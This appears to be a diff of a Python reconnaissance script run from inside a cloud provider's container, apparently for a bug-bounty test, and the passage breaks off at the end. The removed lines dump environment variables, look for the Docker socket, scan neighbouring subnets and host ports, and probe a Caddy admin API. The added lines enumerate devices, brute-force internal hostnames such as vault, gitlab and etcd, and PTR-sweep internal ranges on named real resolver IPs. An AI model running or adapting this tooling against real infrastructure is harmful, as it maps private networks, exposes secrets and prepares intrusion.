@@ -1,86 +1,68 @@
-import socket, os, sys, time, threading, urllib.request, subprocess, json
+import os, sys, time, subprocess, threading, socket
 
-M = "TWRT2"
+M = "TWRT3"
 lk = threading.Lock()
 def p(*a):
     with lk:
         print(M, *a, flush=True)
 
-def sh(cmd):
+def dig(args, to=6):
     try:
-        return subprocess.run(["sh","-c",cmd], capture_output=True, timeout=10).stdout.decode()[:900]
+        r = subprocess.run(["dig", "+time=2", "+tries=1", "+short"] + args, capture_output=True, timeout=to)
+        return r.stdout.decode().strip().replace("\n", ",")
     except Exception as e:
-        return "ERR %s" % e
+        return "ERR %s" % type(e).__name__
 
-p("ENV", json.dumps({k: v[:60] for k, v in os.environ.items()}))
-p("CGROUP", sh("cat /proc/1/cgroup").replace("\n"," | "))
-p("DOCKERSOCK", sh("ls -la /var/run/ 2>/dev/null | head -20").replace("\n"," | "))
-p("HOSTDOCKER", sh("getent hosts host.docker.internal"))
+RES = ["@85.193.93.193", "@85.193.93.194"]
+p("MOUNTS", subprocess.run(["sh","-c","wc -l < /proc/self/mountinfo; grep -c . /proc/self/mountinfo"],capture_output=True).stdout.decode().strip())
+p("DEV", subprocess.run(["sh","-c","ls -la /dev | head -40"],capture_output=True).stdout.decode()[:900].replace("\n"," | "))
+p("BLOCKDEV", subprocess.run(["sh","-c","ls -la /dev/sd* /dev/vd* /dev/nvme* /dev/dm-* 2>&1 | head"],capture_output=True).stdout.decode()[:300].replace("\n"," | "))
 
-# 1) enumerate neighbours via Docker embedded DNS (PTR), no traffic to the containers
-def ptr(a):
-    try:
-        n = socket.gethostbyaddr(a)[0]
-        if n != a:
-            p("PTR", a, n)
-    except Exception:
-        pass
+# control: does the internal resolver answer at all
+for r in RES:
+    p("CTL", r, "api.timeweb.cloud ->", dig([r, "api.timeweb.cloud", "A"]))
 
-for net in ["172.18.0", "172.17.0", "172.19.0", "172.20.0"]:
-    ths = [threading.Thread(target=ptr, args=("%s.%d" % (net, i),)) for i in range(1, 255)]
-    for i in range(0, len(ths), 40):
-        b = ths[i:i+40]
-        for t in b: t.start()
-        for t in b: t.join()
-    p("PTRSCAN-DONE", net)
+# PTR of known internal addresses
+known = ["192.168.3.152", "192.168.4.72", "192.168.1.5", "192.168.1.6", "192.168.1.7", "192.168.1.10",
+         "85.193.93.193", "85.193.93.194", "92.53.116.23", "92.53.116.108", "5.129.192.242",
+         "2.59.43.76", "91.222.239.37", "92.53.105.61", "89.223.126.215", "147.45.143.121"]
+for a in known:
+    out = dig(["@85.193.93.193", "-x", a])
+    p("PTR", a, out if out else "-")
+    time.sleep(0.2)
 
-# 2) host ports: admin/agent surfaces
-HOSTS = ["172.18.0.1", "172.17.0.1"]
-PORTS = [21,25,53,111,135,139,445,873,1337,1880,2049,3000,3306,3128,4000,4040,4369,5000,5432,5555,
-         5672,6000,6379,7000,7777,8000,8008,8080,8081,8088,8090,8123,8443,8500,8600,8888,9001,9090,
-         9091,9093,9200,9300,9999,11211,15672,27017,50051,2019,2375,2376,9100]
-def tcp(tag, h, pt, to=1.5):
-    t = time.time()
-    try:
-        s = socket.create_connection((h, pt), timeout=to)
-        try:
-            s.settimeout(1.2)
-            banner = s.recv(120)
-        except Exception:
-            banner = b""
-        s.close()
-        p("TCP", tag, "%s:%s" % (h, pt), "OPEN", repr(banner[:100]))
-    except ConnectionRefusedError:
-        pass
-    except Exception as e:
-        p("TCP", tag, "%s:%s" % (h, pt), type(e).__name__)
+# internal names by convention
+zones = ["timeweb.local", "tw.local", "internal", "timeweb.ru", "timeweb.cloud", "timeweb.com", "twc1.net"]
+names = ["registry", "harbor", "vault", "consul", "gitlab", "git", "grafana", "prometheus", "buildkit",
+         "agent", "controller", "api-internal", "internal", "cms", "directus", "k8s", "etcd", "nexus"]
+for z in zones:
+    for n in names:
+        fqdn = "%s.%s" % (n, z)
+        out = dig(["@85.193.93.193", fqdn, "A"])
+        if out and "ERR" not in out:
+            p("NAME", fqdn, out)
+        time.sleep(0.06)
+    p("ZONE-DONE", z)
 
-ths = []
-for h in HOSTS:
-    for pt in PORTS:
-        ths.append(threading.Thread(target=tcp, args=("host", h, pt)))
-for i in range(0, len(ths), 30):
-    b = ths[i:i+30]
-    for t in b: t.start()
-    for t in b: t.join()
-p("HOSTSCAN-DONE")
+# zone metadata
+for z in ["timeweb.local", "tw.local", "timeweb.ru", "timeweb.cloud"]:
+    p("SOA", z, dig(["@85.193.93.193", z, "SOA"]))
+    p("NS", z, dig(["@85.193.93.193", z, "NS"]))
 
-# 3) the caddy sidecar found by PTR
-for pt in [80, 443, 2019, 8080]:
-    tcp("caddy", "172.18.0.4", pt)
+# PTR sweep over the subnet that hosts the internal Directus, throttled
+def sweep(net, lo, hi, res="@85.193.93.193"):
+    found = 0
+    for i in range(lo, hi):
+        a = "%s.%d" % (net, i)
+        out = dig([res, "-x", a], to=4)
+        if out and "ERR" not in out:
+            p("SWEEP", a, out)
+            found += 1
+        time.sleep(0.12)
+    p("SWEEP-DONE", net, "found=%d" % found)
 
-def http(url, hdrs=None):
-    try:
-        r = urllib.request.urlopen(urllib.request.Request(url, headers=hdrs or {"X-Bug-Bounty":"Beltas"}), timeout=5)
-        b = r.read(400)
-        p("HTTP", url, r.status, repr(b[:300]))
-    except Exception as e:
-        p("HTTP", url, "ERR %s:%s" % (type(e).__name__, str(e)[:120]))
-
-http("http://172.18.0.4:2019/config/")
-http("http://172.18.0.4/")
-http("https://172.18.0.1/")
-p("DONE2")
+sweep("192.168.3", 1, 255)
+p("DONE3")
 
 import http.server, socketserver
 class H(http.server.BaseHTTPRequestHandler):
